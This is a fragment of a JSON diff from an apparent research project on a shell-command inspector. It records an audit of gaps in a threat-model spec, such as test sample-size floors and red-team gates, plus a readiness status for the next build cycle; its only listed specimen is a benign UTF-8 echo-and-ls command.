+      "blind_spot": "03_threat_model_and_hypotheses.json sets strict TPR/FPR percentages (100% TPR, 0% FPR) without specifying minimum corpus sample sizes (n), risking under-powered Clopper-Pearson intervals on small test suites. Furthermore: (1) benign_desktop lacks an explicit requirement for internationalized UTF-8 commands/paths and single trailing-newline pastes; (2) H2 lacks a concrete golden AST fixture count; (3) H8 lacks an explicit anti-strawman rule for the ShellCheck-style baseline; (4) H9 and H10 lack explicit test gates for the newly uncovered kernel/Wayland/GTK3 edge vectors (RS-07..RS-14).",
+      "attack_specimens_inert": [
+        "Benign UTF-8: echo 'Café naïve — 日本語' && ls ~/Documents/résumé.pdf\n"
+      ],
+      "hardening_recommendation": "Tighten 03_threat_model_and_hypotheses.json with explicit minimum sample-size floors (dev_B >= 60, blind_B >= 40 held-out unseen, benign_desktop >= 60 including >= 10 internationalized UTF-8 and trailing-newline commands, golden AST fixtures >= 50), mandate Clopper-Pearson 95% CIs and McNemar p-value reporting for H8 against a non-trivial static baseline, and add explicit verification gates for RS-01 through RS-14 across H1-H14.",
+      "risk_check_gate": "All Cycle 2-8 evaluation harnesses assert minimum sample-size floors and newly hardened red-team checks before declaring any hypothesis PASSED.",
+      "spec_tightened": true
+    }
+  ],
+  "cycle2_readiness": {
+    "status": "READY_FOR_CYCLE_2",
+    "blocking_gaps_remaining": 0,
+    "spec_files_hardened": [
+      "research_bash_inspector/docs/02_hearthshell_architecture.md",
+      "research_bash_inspector/docs/03_threat_model_and_hypotheses.json"
+    ],
+    "next_cycle_focus": "Cycle 2 — Pillar A (hs_lex_core.h/.c zero-malloc C11 pre-scanner + hearthshell_parser.py POSIX/GNU Bash AST with exact heredoc queue & VT100 spoof diff) + ASan/UBSan verification."
+  }
+}
